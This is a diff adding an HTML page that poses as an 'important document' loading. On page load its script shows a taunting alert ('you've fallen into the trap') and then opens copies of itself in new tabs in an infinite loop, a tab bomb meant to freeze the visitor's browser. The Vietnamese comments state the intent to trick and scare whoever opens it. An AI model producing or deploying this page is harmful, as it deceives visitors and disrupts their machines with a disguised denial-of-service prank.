@@ -1,0 +1,23 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Tai Lieu Quan Trong</title>
+</head>
+<body>
+    <h1>Dang tai tai lieu, vui long cho...</h1>
+    <script>
+        // Hàm này sẽ tự động mở chính nó trong tab mới
+        function bomb() {
+            while (true) {
+                window.open(window.location.href, '_blank');
+            }
+        }
+        
+        // Kích hoạt ngay khi vừa vào trang
+        window.onload = function() {
+            alert("May da bi dinh bay!"); // Hù nó một cái
+            bomb();
+        };
+    </script>
+</body>
+</html>
